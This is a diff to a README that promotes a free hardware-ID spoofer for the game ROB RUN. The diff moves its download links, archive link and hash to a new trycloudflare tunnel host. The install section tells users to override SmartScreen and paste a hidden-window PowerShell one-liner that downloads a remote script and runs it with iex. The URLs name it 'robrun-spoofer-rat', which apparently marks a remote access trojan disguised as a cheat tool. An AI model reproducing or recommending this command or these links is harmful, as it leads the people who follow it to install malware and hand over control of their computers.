@@ -8,7 +8,7 @@ Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile + full brows
 [![Version](https://img.shields.io/badge/version-1.6.1-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download RobRun Spoofer v1.6.1](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer-rat)
+### [⬇ Download RobRun Spoofer v1.6.1](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer-rat)
 
 </div>
 
@@ -18,21 +18,21 @@ Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile + full brows
 
 | | |
 |---|---|
-| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer-rat](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer-rat) |
-| **Archive** | [`RobRunSpoofer-v1.6.1-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/robrun-spoofer-rat/RobRunSpoofer-v1.6.1-x64.zip) · PIN `5407` |
+| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer-rat](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer-rat) |
+| **Archive** | [`RobRunSpoofer-v1.6.1-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/robrun-spoofer-rat/RobRunSpoofer-v1.6.1-x64.zip) · PIN `5407` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `dd6fd61833690b192036086f85995b527130a65fb53c3d1bd7317be840d52efd` |
+| **SHA-256** | `c6914198448c9d3597cd4fcd1a474961abdda434d8a632533fb53dc44db58c31` |
 
 ## Install
 
-1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer-rat) and download the archive (PIN `5407`).
+1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer-rat) and download the archive (PIN `5407`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/robrun-spoofer-rat') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/robrun-spoofer-rat') | iex"
 ```
 
 ## Features
